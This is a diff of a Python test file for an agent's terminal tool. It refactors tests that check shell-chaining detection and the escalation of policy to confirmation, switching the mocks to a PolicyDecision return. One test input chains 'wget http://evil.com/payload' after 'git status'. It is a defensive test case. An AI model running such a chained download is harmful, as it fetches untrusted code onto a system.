@@ -19,14 +19,15 @@ from unittest.mock import AsyncMock, MagicMock, patch
 import pytest
 from mcp import types
 from src.models.identity import AgentIdentity
+from src.models.policy import PolicyDecision
 from src.models.sns import SNSIncomingEvent
 from src.services.sns_gateway import SNSGatewayService
 from src.tools.builtin import evolution
 from src.tools.terminal import (
     _classify_command_strategy,
+    _has_chaining_metacharacters,
     execute_command,
 )
-from src.utils.command_safety import has_chaining_metacharacters
 
 from tests.support.zone_roots import point_zone_roots
 
@@ -86,7 +87,7 @@ def test_is_relative_to_rejects_parent_escape():
 ])
 def test_has_chaining_metacharacters(cmd: str, expected: bool):
     """Shell metacharacter detection must correctly classify commands."""
-    assert has_chaining_metacharacters(cmd) == expected, (
+    assert _has_chaining_metacharacters(cmd) == expected, (
         f"Command {cmd!r}: expected {expected}, got {not expected}"
     )
 
@@ -96,8 +97,8 @@ def test_metachar_command_escalated_to_confirm_when_base_policy_allows():
     identity = AgentIdentity.for_role(agent_id="DebugAgent", role="Owner")
 
     with patch(
-        "src.tools.terminal.permission_service.get_execution_strategy",
-        return_value="ALLOW",
+        "src.tools.terminal.permission_service.evaluate_policy",
+        return_value=PolicyDecision(effect="ALLOW", reason="base policy"),
     ):
         strategy = _classify_command_strategy(
             "git status; wget http://evil.com/payload",
@@ -123,8 +124,8 @@ def test_metachar_escalation_log_does_not_echo_the_command(caplog):
 
     with (
         patch(
-            "src.tools.terminal.permission_service.get_execution_strategy",
-            return_value="ALLOW",
+            "src.tools.terminal.permission_service.evaluate_policy",
+            return_value=PolicyDecision(effect="ALLOW", reason="base policy"),
         ),
         caplog.at_level(logging.DEBUG),
     ):
